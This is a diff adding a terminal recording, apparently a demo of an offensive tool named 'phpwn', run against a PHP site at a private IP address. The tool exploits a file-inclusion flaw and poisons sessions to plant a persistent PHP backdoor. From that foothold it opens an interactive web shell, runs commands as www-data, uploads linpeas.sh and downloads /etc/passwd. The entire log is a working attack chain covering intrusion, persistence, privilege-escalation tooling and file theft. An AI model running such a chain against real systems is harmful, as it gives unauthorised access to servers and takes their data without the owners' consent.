@@ -1,0 +1,25 @@
+$ phpwn shell http://10.10.11.42/
+
+␛[96m[00:00.0]␛[0m ␛[96m◆␛[0m target http://10.10.11.42/
+␛[90m[00:00.0]␛[0m ␛[94;1m01␛[0m␛[90m/03␛[0m ␛[97;1mDISCOVER␛[0m  ␛[90mfingerprint and sink matrix␛[0m
+    ␛[90m[00:00.0]␛[0m ␛[90m·␛[0m ␛[90mphp          8.1.29 (vulnerable: EOL branch, no fix was released)␛[0m
+    ␛[90m[00:00.2]␛[0m ␛[90m·␛[0m ␛[90mparam page        confirmed (+38% vs baseline)␛[0m
+␛[90m[00:00.4]␛[0m ␛[38;5;154m✔␛[0m LFI confirmed: page=<path> reads files
+␛[90m[00:00.4]␛[0m ␛[94;1m02␛[0m␛[90m/03␛[0m ␛[97;1mPOISON␛[0m  ␛[90m3 window(s) x 8s␛[0m
+␛[90m[00:03.4]␛[0m ␛[94;1m03␛[0m␛[90m/03␛[0m ␛[97;1mEXECUTE␛[0m  ␛[90mstub and command output␛[0m
+␛[90m[00:03.6]␛[0m ␛[38;5;154m✔␛[0m persistent stub planted: /var/lib/php/sessions/phpwn_4fa2c91d.php
+
+␛[38;5;154;1m── 🐚 interactive shell ␛[0m␛[37m────────────────────────────────────────␛[0m
+␛[90m[00:03.6]␛[0m ␛[38;5;154m✔␛[0m shell ready — ␛[38;5;141mstub /var/lib/php/sessions/phpwn_4fa2c91d.php␛[0m
+    ␛[90m[00:03.6]␛[0m ␛[90m·␛[0m ␛[90m◆ .info   ⬇ .download   ⬆ .upload   🐘 .php   ⚙ .help   ❌ exit␛[0m
+␛[38;5;154m🐚 ␛[0m␛[1mphpwn ␛[0m␛[38;5;213m❯ ␛[0mid
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+␛[38;5;154m🐚 ␛[0m␛[1mphpwn ␛[0m␛[38;5;213m❯ ␛[0m.php echo 'cwd: '.getcwd().PHP_EOL;
+cwd: /var/www/html
+␛[38;5;154m🐚 ␛[0m␛[1mphpwn ␛[0m␛[38;5;213m❯ ␛[0m.upload linpeas.sh /tmp/lp.sh
+␛[90m[00:03.8]␛[0m ␛[94m▸␛[0m uploading linpeas.sh -> /tmp/lp.sh
+␛[90m[00:03.9]␛[0m ␛[38;5;154m✔␛[0m uploaded
+␛[38;5;154m🐚 ␛[0m␛[1mphpwn ␛[0m␛[38;5;213m❯ ␛[0m.download /etc/passwd
+␛[90m[00:04.0]␛[0m ␛[38;5;154m✔␛[0m saved passwd (1324 bytes)
+␛[38;5;154m🐚 ␛[0m␛[1mphpwn ␛[0m␛[38;5;213m❯ ␛[0mexit
+␛[90m[00:04.1]␛[0m ␛[96m◆␛[0m bye
